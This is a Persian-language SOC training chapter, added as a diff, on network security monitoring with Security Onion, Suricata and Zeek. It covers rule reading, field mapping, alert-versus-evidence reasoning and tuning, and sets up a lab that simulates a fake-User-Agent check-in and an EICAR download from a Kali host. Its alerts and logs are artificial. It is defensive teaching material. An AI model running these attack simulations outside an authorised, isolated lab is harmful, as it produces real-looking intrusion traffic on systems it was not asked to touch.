@@ -1,0 +1,1367 @@
+# L1-05 : Network security monitoring
+
+> نسخه‌ها و مرجع‌های این فصل : Security Onion 2.4.211 روی so01 (همان L1-03، با Suricata از خط 8.0 و Zeek از خط 8.0 که این نسخه همراه دارد)، ruleset پیش‌فرض ET Open در SO، مستندات Suricata 8.0.x (آخرین patch بالادستی که پیدا کردم 8.0.7 در سپتامبر 2026 است)، Wazuh 4.14.11، Windows 11 24H2 (build 26100) روی WS01، Windows Server 2022 روی DC01، Sysmon 15.x با schema 4.9x و config ‏sysmon-modular، Ubuntu Server 24.04 روی SRV-LNX01 به‌عنوان ماشین تحلیل، Kali روی 10.10.99.5، MITRE ATT&CK v20.1.
+> وب‌سرچ در این فصل در دسترس بود و استفاده شد. نام فیلدهای Zeek و alert در SO 2.4 را مستقیم از ingest parser‌های مخزن Security Onion (شاخه‌ی 2.4/main) خواندم. فهرست منابع و موارد نامطمئن در انتهای بخش 10 است.
+> نمونه‌ها ساختگی هستند : همه‌ی alert‌ها، رکوردهای Zeek، eve.json، تکه‌های PCAP، process tree‌ها و خروجی اسکریپت‌ها برای آموزش ساخته شده‌اند و از lab زنده گرفته نشده‌اند. با هم و با فصل‌های L1-01 تا L1-04 سازگارند.
+> اسکریپت‌ها، rule‌ها و config‌های این فصل در محیط نوشتن اجرا نشده‌اند. اولین اجرا در lab خودت تست واقعی آن‌هاست. قبل از هر اجرا متن فایل را بخوان.
+> زمان‌ها به UTC هستند. وقت تهران UTC+03:30 است، بدون DST.
+> تاریخ نمونه‌ها : تمرین lab بخش 3 چهارشنبه 9 دسامبر 2026 روی WS02 است (با change record ‏CHG-L105-01). سناریوی بخش 4 جمعه 11 دسامبر 2026 روی WS01 است، با ticket ‏T-1046. پرونده‌ی T-1040 فصل L1-04 (10 دسامبر، WS02) جداست و به این فصل ربطی ندارد.
+> پیش‌نیاز : BASE-05 (خواندن PCAP، Zeek در یک نگاه، tshark)، L1-01 (triage، verdict، escalation)، L1-03 (lab، mirror، SO، HOME_NET، canary ‏2100498). این فصل چیزهایی را که BASE-05 درس داد تکرار نمی‌کند؛ فقط ارجاع می‌دهد.
+> فایل‌های همراه در پوشه‌ی `L1-05/` :
+> `L1-05-suricata.rules`، `L1-05-threshold.conf`، `L1-05-wazuh-rules.xml`، `L1-05-wazuh-agent-defender.xml`، `L1-05-Set-LabDnsZone.ps1`، `L1-05-Invoke-UaSimulation.ps1`، `L1-05-lab-http-server.py`، `L1-05-nsm-pivot.sh`، `L1-05-alert-noise-report.py`، `L1-05-nsm-triage-checklist.md`.
+
+## 1. هدف فصل
+
+‏Suricata می‌گوید «این الگو را دیدم».
+‏Zeek می‌گوید «این اتصال این شکلی بود».
+‏PCAP می‌گوید «این بایت‌ها رد و بدل شد».
+‏host می‌گوید «این process این کار را کرد».
+در این فصل یاد می‌گیری این چهار را به هم وصل کنی، و فرق «alert آمد» با «اتفاق افتاد» را با evidence ثابت کنی.
+در SOC واقعی این کار روزانه‌ی Tier 1 و Tier 2 روی هر کنسول NSM است : Security Onion، Corelight، Arkime، یا ماژول شبکه‌ی یک SIEM.
+و نیمه‌ی دوم کار هم همین‌جاست : rule ای که روزی صد بار بی‌دلیل fire می‌شود را درست ساکت کنی، بدون این‌که کور شوی.
+
+## 2. مفاهیم
+
+### 2.1 از یک مثال شروع کنیم : alert ای که «ثابت می‌کند»
+
+جمعه، ساعت 10:02 UTC.
+در Alerts ‏Security Onion یک سطر تازه :
+
+```text
+L1-05 USER_AGENTS legacy MSIE 6.0 on Windows XP User-Agent from LAN host    10.10.10.21 -> 10.10.99.5:80    count 2
+```
+
+‏junior : «WS01 آلوده است. User-Agent بدافزار. isolate کنیم.»
+یک junior دیگر : «حتماً یک نرم‌افزار قدیمی است. false positive. ببندیم.»
+هر دو یک اشتباه دارند : هر دو از روی alert حکم دادند.
+
+‏alert فقط یک جمله را ثابت می‌کند : «یک بسته با این رشته در این buffer از این IP رد شد.»
+این جمله را نمی‌گوید :
+- جواب سرور چه بود.
+- چیزی دانلود شد یا نه.
+- کدام process روی WS01 این درخواست را فرستاد.
+- این اولین بار بود یا هر پنج دقیقه تکرار می‌شود.
+
+جواب هر کدام در یک منبع دیگر است.
+این فصل یعنی همین مسیر : از alert به conn، از conn به http و files و dns، از آن‌ها به PCAP، و از شبکه به host.
+در بخش 4 همین alert را تا verdict می‌بریم. نتیجه، هیچ‌کدام از دو حکم بالا نیست.
+
+### 2.2 سه لایه‌ی داده در Security Onion
+
+‏BASE-05 بخش 2.2 سه شکل داده‌ی شبکه را گفت : full PCAP، metadata و flow.
+در Security Onion این‌ها سه موتور جدا هستند که روی همان ترافیک mirror کار می‌کنند :
+
+```mermaid
+flowchart LR
+  M["mirror span-lan<br/>bond0 روی so01"] --> S["Suricata<br/>alert روی rule"]
+  M --> Z["Zeek<br/>metadata هر اتصال"]
+  M --> P["PCAP<br/>در lab ما : Suricata، /nsm/suripcap"]
+  S --> ES["Elasticsearch روی so01"]
+  Z --> ES
+  ES --> UI["SOC : Alerts، Hunt، Dashboards"]
+  P --> UIP["SOC : PCAP"]
+```
+
+| لایه | موتور در SO 2.4 | به چه سؤالی جواب می‌دهد | نگه‌داری در lab |
+|---|---|---|---|
+| ‏alert | ‏Suricata با ruleset ‏ET Open و rule‌های محلی | آیا الگوی شناخته‌شده‌ای دیده شد؟ | تا پر شدن index |
+| ‏metadata | ‏Zeek (پیش‌فرض SO برای metadata) | چه کسی با چه کسی، کی، چقدر، با چه پروتکلی، چه نامی، چه فایلی؟ | هفته‌ها |
+| ‏full content | ‏PCAP | دقیقاً چه بایت‌هایی رد و بدل شد؟ | ساعت‌ها تا چند روز، تا پر شدن دیسک `/nsm` |
+
+دو نکته‌ی نسخه‌ای که باید بدانی :
+
+- موتور metadata در SO 2.4 به‌صورت پیش‌فرض Zeek است. مستندات Suricata در SO 2.4 می‌گوید از Administration، Configuration، global، `mdengine` می‌شود آن را به SURICATA عوض کرد. ما عوض نمی‌کنیم. همه‌ی این فصل روی Zeek است.
+- موتور PCAP : مستندات SO 2.4 می‌گوید در نصب تازه‌ی Eval یا Standalone، ‏PCAP را Suricata در `/nsm/suripcap/` می‌نویسد. در نصب‌های قدیمی‌تر Stenographer بود و تنظیم `pcapengine` (‏STENO، TRANSITION، SURICATA) جابه‌جایی را کنترل می‌کند. ‏so01 در L1-03 تازه با 2.4.211 نصب شد، پس فرض این فصل Suricata PCAP است. مقدار واقعی را در Administration، Configuration، global، `pcapengine` ببین (بخش 10).
+
+یک پیامد عملی از Suricata PCAP : مستندات می‌گوید Suricata برای PCAP ‏BPF جدا ندارد. یعنی BPF ای که برای کم کردن PCAP بگذاری، alert و metadata را هم کور می‌کند.
+
+### 2.3 ‏Suricata : rule چطور خوانده می‌شود
+
+یک rule سه بخش دارد : action، header و option‌ها.
+
+```text
+alert http $HOME_NET any -> any any (msg:"..."; flow:established,to_server; http.user_agent; content:"MSIE 6.0|3b| Windows NT 5.1"; ... sid:1130020; rev:1;)
+└─┬─┘ └┬─┘ └──┬────┘ └┬┘ └┬┘└┬┘└┬┘ └──────────────────────────────── option‌ها ─────────────────────────────────────┘
+action proto  src   sport dir dst dport
+```
+
+‏action :
+در sensor ‏passive مثل so01 فقط `alert` معنی دارد.
+‏`drop` و `reject` فقط در حالت IPS (inline) کار می‌کنند. sensor روی mirror هیچ چیزی را نمی‌تواند block کند.
+‏Suricata 8 حالت firewall آزمایشی و action‌های جدید هم دارد که به sensor ‏passive ربطی ندارند.
+
+‏header :
+‏protocol می‌تواند لایه‌ی 3 و 4 (`ip`، `tcp`، `udp`) یا app-layer (`http`، `dns`، `tls`، `smb`، …) باشد.
+‏app-layer یعنی Suricata پروتکل را از محتوا تشخیص می‌دهد، نه از پورت. rule ‏`alert http` روی HTTP در پورت 8080 هم fire می‌شود.
+‏`$HOME_NET` در lab ما 10.10.10.0/24 است (L1-03). ‏attacker segment عمداً بیرون است.
+جهت `->` یعنی «از src به dst»، و `<>` یعنی هر دو جهت.
+
+option‌ها، به ترتیب اهمیت برای analyst :
+
+| option | معنی | چرا مهم است |
+|---|---|---|
+| ‏`msg` | متنی که در Alerts می‌بینی | فقط یک برچسب است. هر کس rule بنویسد هر چه بخواهد می‌نویسد |
+| ‏`flow` | ‏`established`، `to_server` یا `to_client` | می‌گوید rule روی request است یا response. جهت alert را از همین می‌فهمی |
+| ‏sticky buffer | مثل `http.user_agent`، `http.host`، `http.uri`، `dns.query`، `tls.sni`، `file.name` | ‏content بعد از آن فقط در همان بخش جست‌وجو می‌شود. همین دقت rule را تعیین می‌کند |
+| ‏`content` | رشته یا بایت. ‏`3b` بین دو خط عمودی یعنی بایت hex ‏0x3B، همان `;` | ‏`;` جداکننده‌ی option است، پس داخل content باید hex یا escape شود |
+| ‏modifier | ‏`nocase`، `startswith`، `endswith`، `fast_pattern`، `isdataat` | تفاوت «شامل است» با «دقیقاً همین است» |
+| ‏`classtype` | دسته، و از روی آن priority | ‏severity در کنسول از این می‌آید، نه از واقعیت |
+| ‏`target` | ‏`src_ip` یا `dest_ip` : کدام طرف «هدف» است | در eve.json فیلد source و target می‌سازد. جهت را برای analyst روشن می‌کند |
+| ‏`metadata` | ‏key-value آزاد : تاریخ، ATT&CK، نویسنده | برای پیدا کردن و مدیریت rule، نه برای تشخیص |
+| ‏`sid`، `rev`، `gid` | شناسه، نسخه‌ی rule، generator (برای rule معمولی 1) | ‏SID ‏1000000 تا 1999999 برای استفاده‌ی محلی است. هر فصل این کتاب بازه‌ی خودش را دارد |
+| ‏`threshold` یا `detection_filter` | محدود کردن تعداد alert داخل خود rule | طبق مستندات 8.0 هر دو در یک rule مجاز نیستند |
+
+‏ruleset :
+‏SO 2.4 به‌صورت پیش‌فرض ET Open را دارد. rule‌های ET با پیشوند دسته می‌آیند : `ET POLICY`، `ET INFO`، `ET USER_AGENTS`، `ET MALWARE`، `ET SCAN` و …
+دسته نشان می‌دهد نویسنده rule را برای چه نوشته : `INFO` و `POLICY` معمولاً «این اتفاق افتاد» است، نه «حمله».
+شماره‌ی SID هیچ rule ای از ET را در این فصل از حافظه نمی‌نویسم. اگر لازم شد، rule را در Detections با متن msg پیدا کن.
+
+### 2.4 ‏Zeek : پنج log این فصل و نامشان در Security Onion
+
+‏BASE-05 بخش 2.10 فیلدهای خام Zeek را گفت (`conn_state`، `history` و …).
+مشکل : در Hunt ‏SO اسم فیلدها عوض شده.
+‏ingest parser‌های SO 2.4 فیلدهای Zeek را به نام‌های ECS‌مانند تبدیل می‌کنند. این جدول را از خود parser‌ها خواندم :
+
+| ‏log ‏Zeek | ‏`event.dataset` در SO | فیلد خام Zeek | نام در Hunt ‏SO 2.4 |
+|---|---|---|---|
+| همه | – | ‏`ts`، `uid`، `id.orig_h`، `id.orig_p`، `id.resp_h`، `id.resp_p`، `community_id` | ‏`@timestamp`، `log.id.uid`، `source.ip`، `source.port`، `destination.ip`، `destination.port`، `network.community_id` |
+| ‏conn | ‏`conn` | ‏`service`، `duration`، `orig_bytes`، `resp_bytes`، `conn_state`، `history`، `proto` | ‏`network.protocol`، `event.duration`، `client.bytes`، `server.bytes`، `connection.state`، `connection.history`، `network.transport` |
+| ‏dns | ‏`dns` | ‏`query`، `qtype_name`، `rcode_name`، `answers` | ‏`dns.query.name`، `dns.query.type_name`، `dns.response.code_name`، `dns.answers.name` (و IP‌ها در `dns.resolved_ip`) |
+| ‏http | ‏`http` | ‏`method`، `host`، `uri`، `user_agent`، `status_code`، `resp_mime_types`، `resp_fuids` | ‏`http.method`، `http.virtual_host`، `http.uri`، `http.useragent`، `http.status_code`، `file.resp_mime_types`، `log.id.resp_fuids` |
+| ‏ssl | ‏`ssl` | ‏`server_name`، `version`، `subject`، `issuer`، `ja3`، `ja4` | ‏`ssl.server_name`، `ssl.version`، `ssl.certificate.subject`، `ssl.certificate.issuer`، `hash.ja3`، `hash.ja4` |
+| ‏files | ‏`file` (مفرد) | ‏`fuid`، `mime_type`، `md5`، `sha1`، `filename`، `source`، `total_bytes` | ‏`log.id.fuid`، `file.mime_type`، `hash.md5`، `hash.sha1`، `file.name`، `file.source`، `file.bytes.total` |
+
+سه دامی که این جدول از آن نجاتت می‌دهد :
+
+- ‏host در http.log به `http.virtual_host` می‌رود، نه `http.host`. query با `http.host` در SO 2.4 هیچ چیز برنمی‌گرداند و تو فکر می‌کنی «ترافیکی نبود».
+- ‏User-Agent ‏`http.useragent` است، بدون underscore.
+- ‏dataset فایل‌ها `file` است، نه `files`.
+
+‏`connection.state_description` را هم parser می‌سازد : برای `SF` متن «Normal SYN/FIN completion» و برای `S0` متن «Connection attempt seen, no reply». برای junior مفید است؛ برای query از خود `connection.state` استفاده کن.
+‏sha256 در parser فایل‌ها نگاشت نداشت. ممکن است در pipeline دیگری اضافه شود. در lab با باز کردن یک رکورد `file` ببین `hash.sha256` هست یا نه (بخش 10).
+
+### 2.5 چسب‌ها : community_id، uid و fuid
+
+مشکل : Suricata و Zeek دو برنامه‌ی جدا هستند. هر کدام شناسه‌ی خودش را دارد.
+‏Suricata برای هر flow یک `flow_id` می‌سازد. Zeek یک `uid` مثل `CqT1aB3xY7kL2mN9p4`.
+این دو هیچ ربطی به هم ندارند.
+
+راه‌حل : **Community ID**.
+یک hash استاندارد از 5-tuple (پروتکل، IP و پورت دو طرف) با یک seed.
+هر ابزاری که آن را حساب کند، برای همان اتصال همان مقدار را می‌دهد : Suricata، Zeek، Arkime، و حتی بعضی EDR‌ها.
+شکلش این است : `1:` و بعد یک base64 ‏SHA1. نسخه‌ی 1 تنها نسخه است.
+مستندات SO 2.4 می‌گوید Suricata با پشتیبانی داخلی Community ID روشن است، و برای log‌هایی که خودشان مقدار ندارند، Elasticsearch آن را با processor حساب می‌کند.
+
+```mermaid
+flowchart LR
+  A["alert Suricata<br/>network.community_id"] -->|"همان community_id"| C["conn Zeek<br/>log.id.uid = CqT1..."]
+  C -->|"همان uid"| H["http Zeek<br/>log.id.resp_fuids = FhX2..."]
+  C -->|"همان uid"| D2["... هر log دیگر Zeek روی این اتصال"]
+  H -->|"fuid"| F["file Zeek<br/>log.id.fuid، hash.md5"]
+  C -->|"5-tuple و زمان"| P["PCAP"]
+  D["dns Zeek<br/>اتصال دیگر : WS01 به DC01:53"] -. "فقط با نام و زمان" .-> H
+```
+
+دو چیز در این نمودار مهم است :
+
+- ‏DNS یک اتصال جداست (WS01 به DC01، پورت 53). هیچ community_id یا uid مشترکی با اتصال HTTP ندارد. وصلش با «نامی که http.virtual_host دارد» و «زمانی که کمی قبل‌تر است» انجام می‌شود.
+- ‏community_id برای یک 5-tuple است. اگر همان client و سرور با پورت مبدأ دیگر وصل شوند، community_id دیگری دارند. برای «همه‌ی اتصال‌های WS01 به 10.10.99.5» با IP جست‌وجو کن، نه با community_id.
+
+‏action ‏Correlate در Alerts و Hunt دقیقاً همین را می‌کند : طبق مستندات 2.4 بر اساس Community ID، ‏uid، ‏fuid و … رکوردهای مرتبط را پیدا می‌کند.
+
+### 2.6 نماهای Security Onion و کار هر کدام
+
+| نما | برای چه | چه چیزی را نشان نمی‌دهد |
+|---|---|---|
+| ‏Alerts | صف triage. ‏alert‌های NIDS و HIDS، پیش‌فرض group‌شده با `rule.name` و `event.module`، بازه‌ی 24 ساعت | هیچ log ‏Zeek. فقط چیزی که rule ای رویش fire شد |
+| ‏Hunt | ‏query آزاد روی همه‌ی index‌ها با group by. محل اصلی investigation | خودش حکم نمی‌دهد. نتیجه به اندازه‌ی query تو خوب است |
+| ‏Dashboards | نماهای آماده برای هر dataset، از جمله یک dashboard برای Community ID | جزئیات یک اتصال را کمتر از Hunt نشان می‌دهد |
+| ‏PCAP | گرفتن و دیدن بسته‌های یک stream، و دانلود فایل pcap | چیزی که در بازه‌ی نگه‌داری نیست |
+| ‏Cases | پرونده : observable، evidence، comment | ‏ticket ‏L1-01 جای خودش را دارد. در این lab ticket همچنان مرجع است |
+| ‏Detections | مدیریت rule‌ها (از 2.4.70) : فعال و غیرفعال، rule محلی، و tuning با سه نوع override | ‏alert‌ها را نشان نمی‌دهد |
+
+‏action‌های منوی هر event در Alerts، طبق مستندات 2.4 : Hunt، Add to Case، Correlate، PCAP، Google، VirusTotal، و برای log‌هایی که `process.entity_id` دارند چند گزینه‌ی Process.
+گزینه‌ی Tune Detection هم در منو هست و مستقیم به rule در Detections می‌برد.
+در ردیف هر alert : زنگ برای acknowledge، و علامت تعجب آبی برای escalate به Cases.
+
+دو هشدار درباره‌ی Google و VirusTotal :
+- این‌ها یعنی مقدار انتخاب‌شده به یک سرویس بیرونی می‌رود. hash عمومی بی‌خطر است. URL داخلی، نام host مشتری یا آدرس ایمیل نه.
+- در lab ما اینترنت بسته است (L1-03). در کار مشتری، قبل از هر lookup بپرس این مقدار محرمانه است یا نه.
+
+یک دام escalate : مستندات Cases در 2.4 می‌گوید escalate همان سطری را می‌برد که می‌بینی. اگر در نمای group‌شده escalate کنی، فقط خلاصه‌ی گروه به case می‌رود، نه جزئیات alert. اول group را باز کن.
+
+### 2.7 ‏alert در برابر evidence
+
+این مهم‌ترین مفهوم فصل است.
+
+‏alert : یک ادعا. «شرط این rule برقرار شد.»
+‏evidence : یک واقعیت مستقل که با زمان و منبع مشخص، چیزی را درباره‌ی اتفاق ثابت یا رد می‌کند.
+
+یک alert خودش evidence است، ولی فقط برای ادعای خودش : «این رشته دیده شد.»
+برای هر ادعای دیگر یک evidence دیگر لازم داری :
+
+| ادعا | با alert ثابت می‌شود؟ | evidence ای که ثابتش می‌کند |
+|---|---|---|
+| این رشته در ترافیک بود | بله | خود alert، و بایت در PCAP |
+| اتصال کامل برقرار شد | نه | ‏conn : ‏`connection.state` ‏SF و `connection.history` |
+| سرور جواب داد | نه | ‏http : ‏`http.status_code`، `server.bytes` |
+| فایلی منتقل شد | نه | ‏file : ‏`file.mime_type`، `file.bytes.total`، hash |
+| فایل روی دیسک نوشته شد | نه | ‏host : Sysmon 11، یا Defender 1116 با مسیر |
+| کد اجرا شد | نه | ‏host : Sysmon 1 با image همان فایل |
+| کدام process | نه | ‏host : Sysmon 3 و 22 با `Image` |
+| هنوز ادامه دارد | نه | ‏conn بعد از زمان alert، ریتم |
+
+ترتیب اعتماد هم مهم است :
+
+- ‏PCAP ‏ground truth شبکه است. ولی فقط برای همان بازه‌ای که هنوز هست.
+- ‏Zeek خلاصه‌ی PCAP است. اگر Zeek و PCAP اختلاف داشتند، PCAP برنده است و باید بفهمی چرا (packet loss، offload، parser).
+- ‏alert از همه ضعیف‌تر است. ادعایی است که یک انسان دیگر با یک rule نوشته.
+- ‏host و شبکه همدیگر را تأیید می‌کنند. وقتی هر دو یک داستان را می‌گویند، اطمینان بالا می‌رود. وقتی اختلاف دارند، یکی از دو منبع چیزی را نمی‌بیند.
+
+یک قاعده برای ticket :
+هر جمله در بخش Analysis باید یک evidence با زمان UTC و منبع پشتش باشد. «Suricata گفت بدافزار است» جمله‌ی analysis نیست.
+
+### 2.8 ‏tuning : ساکت کردن بدون کور شدن
+
+‏rule ای که روزی صد بار fire می‌شود، دو هزینه دارد :
+- وقت analyst.
+- مهم‌تر : عادت. بعد از هفته‌ی دوم، کسی آن سطر را نمی‌خواند. روزی که alert واقعی بین آن صد تا بیاید، دیده نمی‌شود.
+
+ابزارهای tuning در SO 2.4 و Suricata، از پهن به باریک :
+
+| ابزار | کجا | چه می‌کند | خطر |
+|---|---|---|---|
+| ‏disable | ‏Detections | ‏rule دیگر اجرا نمی‌شود | کور شدن کامل برای آن رفتار |
+| ‏suppress | ‏Detections، TUNING، Suppress (در threshold.conf نوشته می‌شود) | ‏alert برای یک IP یا شبکه، با track ‏by_src، by_dst یا by_either، نوشته نمی‌شود | کور شدن برای همه‌ی رفتارهای آن rule روی آن IP. rule هنوز اجرا می‌شود و اثرهای دیگرش (مثل flowbit) می‌ماند |
+| ‏threshold | ‏Detections، TUNING، Threshold، یا keyword `threshold` در rule | تعداد alert را محدود می‌کند : `limit`، `threshold`، `both` و در 8.0 `backoff`. track می‌تواند `by_src`، `by_dst`، `by_rule`، `by_both` یا `by_flow` باشد | ریتم و تعداد را از Alerts پنهان می‌کند |
+| ‏modify | ‏Detections، TUNING، Modify (با regex روی متن rule) | منطق rule را عوض می‌کند، مثلاً یک استثنای دقیق اضافه می‌کند | اگر استثنا گشاد باشد، مهاجم پشتش پنهان می‌شود |
+| رفع ریشه | خارج از sensor | علتِ ترافیک را درست می‌کنی | معمولاً کار تیم دیگری است و زمان می‌برد |
+
+نردبان senior برای tuning :
+
+1. اول بفهم چرا fire می‌شود. rule ای که درست fire می‌شود (benign true positive) با rule ای که غلط fire می‌شود (false positive) درمان متفاوتی دارد.
+2. بپرس این rule برای چه رفتار مهاجمی ارزش دارد. بعد هر tuning را با این سؤال بسنج : «آیا هنوز آن رفتار را می‌بینم؟»
+3. باریک‌ترین ابزاری را بردار که نویز را حذف کند : استثنای دقیق بر الگو بهتر از suppress روی IP است، و suppress روی یک IP بهتر از disable.
+4. هر tuning مالک، دلیل و تاریخ بازبینی دارد. در ticket، نه در حافظه‌ی کسی.
+5. بعد از tuning ثابت کن هنوز می‌بینی : یک تست مثبت (بخش 3.12).
+
+یک نکته از مستندات Suricata : در threshold.conf، ‏suppress جلوی اجرای rule را نمی‌گیرد. اگر مشکلت بار CPU است، suppress درمانش نیست.
+و از مستندات SO : override‌های NIDS هر شب backup می‌شوند و با `so-detections-overrides-import` برمی‌گردند. یعنی tuning هم داده‌ی مهمی است و باید مثل config مدیریت شود.
+
+### 2.9 تکنیک‌های این فصل (ATT&CK v20.1)
+
+| تکنیک | ID | کجای فصل |
+|---|---|---|
+| Application Layer Protocol: Web Protocols | T1071.001 | ‏check-in روی HTTP با UA جعلی |
+| Ingress Tool Transfer | T1105 | دانلود `kb5071959.bin` |
+| Command and Scripting Interpreter: PowerShell | T1059.001 | حلقه‌ی `kbupd.ps1` |
+| Command and Scripting Interpreter: JavaScript | T1059.007 | ‏`wscript.exe` با فایل `.js` در سناریو |
+| User Execution: Malicious File | T1204.002 | کاربر فایل `.js` را باز کرد |
+| Lateral Tool Transfer | T1570 | هدف rule ‏SMB در بخش 3.12 |
+| Remote Services: SMB/Windows Admin Shares | T1021.002 | همان |
+| Masquerading: Match Legitimate Resource Name or Location | T1036.005 | دلیل rule ‏1130024 |
+
+‏ATT&CK تکنیکی به نام «User-Agent جعلی» ندارد.
+‏UA جعلی بخشی از اجرای T1071.001 است. در بخش Detection همان تکنیک درباره‌ی بررسی header‌ها صحبت می‌شود.
+
+## 3. SOC in Action
+
+### 3.1 توپولوژی و فایل‌ها
+
+‏lab پایه در L1-03 ساخته شده. این فصل فقط این ماشین‌ها را لازم دارد :
+
+```mermaid
+flowchart LR
+  subgraph ATK["attacker segment 10.10.99.0/24، ایزوله"]
+    K["Kali 10.10.99.5<br/>L1-05-lab-http-server.py :80"]
+  end
+  MT["MikroTik<br/>10.10.10.1 / 10.10.99.1"]
+  subgraph LAN["corp.internal 10.10.10.0/24"]
+    DC["DC01 10.10.10.10<br/>DNS، zone kb-update-check.test"]
+    W2["WS02 10.10.10.22<br/>s.rahimi، تمرین بخش 3"]
+    W1["WS01 10.10.10.21<br/>m.ahmadi، سناریوی بخش 4<br/>مرورگر analyst در بخش 3"]
+    L["SRV-LNX01 10.10.10.30<br/>ماشین تحلیل : zeek، suricata، tshark، jq"]
+    WZ["Wazuh 10.10.10.50"]
+    SO["so01 10.10.10.60<br/>Suricata، Zeek، PCAP"]
+  end
+  W2 -->|"DNS 53"| DC
+  W2 -->|"HTTP 80"| MT --> K
+  W1 & W2 & DC -->|"agent 1514"| WZ
+  LAN -. "OVS mirror span-lan" .-> SO
+  SO -->|"PCAP با scp"| L
+```
+
+| فایل | کجا اجرا می‌شود | کار |
+|---|---|---|
+| ‏`L1-05-suricata.rules` | ‏so01، از Detections. یا آفلاین روی SRV-LNX01 | ‏SID ‏1130020 تا 1130024 |
+| ‏`L1-05-threshold.conf` | فقط آفلاین روی SRV-LNX01 | مقایسه‌ی اثر هر نوع tuning قبل از کلیک در SO |
+| ‏`L1-05-wazuh-agent-defender.xml` | ‏Wazuh manager، agent.conf گروه windows | جمع‌آوری Defender 1116 و 1117 و تغییرات real-time protection |
+| ‏`L1-05-wazuh-rules.xml` | ‏Wazuh manager | ‏rule‌های 101500 تا 101512 برای سمت host |
+| ‏`L1-05-Set-LabDnsZone.ps1` | ‏DC01، PowerShell با دسترسی admin | ‏zone ‏`kb-update-check.test` |
+| ‏`L1-05-lab-http-server.py` | ‏Kali، root | سرور HTTP بی‌خطر : check-in و فایل تست EICAR |
+| ‏`L1-05-Invoke-UaSimulation.ps1` | ‏WS02 در بخش 3، کاربر عادی | حلقه‌ی check-in با UA قدیمی |
+| ‏`L1-05-nsm-pivot.sh` | ‏SRV-LNX01 | ‏pivot آفلاین روی PCAP : Zeek، Suricata، tshark |
+| ‏`L1-05-alert-noise-report.py` | ‏SRV-LNX01 | گزارش نویز هر SID قبل از tuning |
+| ‏`L1-05-nsm-triage-checklist.md` | کنار کنسول | ‏checklist ‏triage هشدار NIDS |
+
+این فصل به lab چه اضافه می‌کند :
+- کانال `Microsoft-Windows-Windows Defender/Operational` در agent.conf گروه `windows`.
+- ‏rule‌های Wazuh در بازه‌ی 101500 تا 101599.
+- ‏rule‌های Suricata محلی در بازه‌ی 1130020 تا 1130029.
+- ‏zone ‏DNS آزمایشی که بعد از تمرین حذف می‌شود.
+هیچ VM جدیدی اضافه نمی‌شود. یک سطر به as-built اضافه کن : «L1-05 : Defender channel، rule‌های 1130020 تا 1130024 و 101500 تا 101512».
+
+درباره‌ی EICAR :
+‏EICAR یک رشته‌ی متنی 68 بایتی است که صنعت آنتی‌ویروس برای تست ساخته. بدافزار نیست و کاری نمی‌کند، ولی همه‌ی AV‌ها، از جمله Defender، آن را تشخیص می‌دهند.
+یعنی یک detection واقعی و یک hash واقعی در Zeek، بدون هیچ ریسک.
+اسکریپت سرور رشته را در زمان اجرا از دو تکه می‌سازد تا خود فایل `.py` روی laptop تو توسط AV پاک نشود.
+
+قاعده‌ی کار با نمونه :
+در این فصل هیچ بدافزار واقعی وجود ندارد.
+در کار واقعی، object ای که از PCAP استخراج می‌کنی را باید بدافزار زنده فرض کنی : باز نکن، اجرا نکن، فقط hash بگیر، و برای تحلیل به شبکه‌ی ایزوله‌ی تحلیل (L2-07) ببر.
+
+### 3.2 آماده‌سازی : SO، Wazuh، snapshot
+
+**1. snapshot.** روی Proxmox host :
+
+```bash
+bash /root/L1-03/L1-03-pve-snapshots.sh snapshot pre_l105 "before L1-05 lab"
+```
+
+‏snapshot با یک نام برای همه (L1-03 بخش 2.9). ‏rollback در پایان یعنی برگشت کامل.
+
+**2. change record.** قبل از هر شبیه‌سازی در lab یک سطر ثبت کن : `CHG-L105-01, 2026-12-09 08:15-09:30 UTC, WS02, L1-05 UA simulation, owner: you`.
+این عادت در بخش 4 ارزشش را نشان می‌دهد : وقتی hunt هفت‌روزه این تمرین را پیدا کند، با سند کنارش می‌گذاری، نه با حافظه.
+
+**3. ‏rule‌های Suricata در SO.** روی WS01 در مرورگر : `https://10.10.10.60`، بعد Detections.
+
+- دکمه‌ی + ، نوع NIDS، و rule ‏1130020 را از `L1-05-suricata.rules` بچسبان. فعالش کن.
+- همین کار را برای 1130021، 1130022، 1130023 و 1130024 تکرار کن. نسخه‌ی کامنت‌شده‌ی rev 2 را نچسبان؛ آن را در 3.12 با override می‌سازیم.
+- قبل از چسباندن، rule را آفلاین تست کن (سر فایل). rule ای که syntax غلط دارد در بعضی نسخه‌ها کل بارگذاری را خراب می‌کند. رفتار دقیق 2.4.211 را نمی‌دانم (بخش 10).
+
+تأیید : در Detections با جست‌وجوی `1130020` باید rule را با وضعیت enabled ببینی.
+بعد از به‌روزرسانی rule‌ها (چند دقیقه)، روی so01 :
+
+```bash
+sudo docker logs so-suricata 2>&1 | grep -iE 'error|1130020' | tail -5
+```
+
+خط خطا برای SID ‏1130020 نباید باشد. اگر rule در Detections هست ولی alert نمی‌دهد، اول همین log را ببین.
+
+**4. ‏Defender در Wazuh.** روی Wazuh manager، بلوک `<localfile>` از `L1-05-wazuh-agent-defender.xml` را داخل `/var/ossec/etc/shared/windows/agent.conf` بگذار :
+
+```bash
+sudo /var/ossec/bin/verify-agent-conf
+sudo cp /root/L1-05/L1-05-wazuh-rules.xml /var/ossec/etc/rules/
+sudo chown wazuh:wazuh /var/ossec/etc/rules/L1-05-wazuh-rules.xml && sudo chmod 660 /var/ossec/etc/rules/L1-05-wazuh-rules.xml
+sudo /var/ossec/bin/wazuh-analysisd -t && sudo systemctl restart wazuh-manager
+```
+
+- ‏`verify-agent-conf` خطای XML را قبل از رسیدن به agent‌ها می‌گیرد.
+- ‏`wazuh-analysisd -t` قبل از restart تست می‌کند. اگر خطا داد، restart نکن.
+- تأیید روی WS02، چند دقیقه بعد : `Select-String -Path 'C:\Program Files (x86)\ossec-agent\shared\agent.conf' -Pattern 'Defender'` باید سطر کانال را نشان دهد.
+
+### 3.3 شبیه‌سازی
+
+**1. ‏DNS روی DC01** (PowerShell با دسترسی admin، با CORP\t0.admin) :
+
+```powershell
+.\L1-05-Set-LabDnsZone.ps1 -Install
+```
+
+خروجی نمونه :
+
+```text
+Created zone kb-update-check.test
+Created A record dl.kb-update-check.test -> 10.10.99.5 (TTL 300)
+Zone kb-update-check.test : present, AD-integrated=True, scope=Domain
+
+HostName RecordType TimeToLive IPv4
+-------- ---------- ---------- ----
+dl       A          00:05:00   10.10.99.5
+```
+
+- اسکریپت فقط نام زیر `.test` و آدرس در 10.10.99.0/24 را قبول می‌کند. ‏`.test` در RFC 6761 رزرو شده و هرگز در اینترنت وجود ندارد.
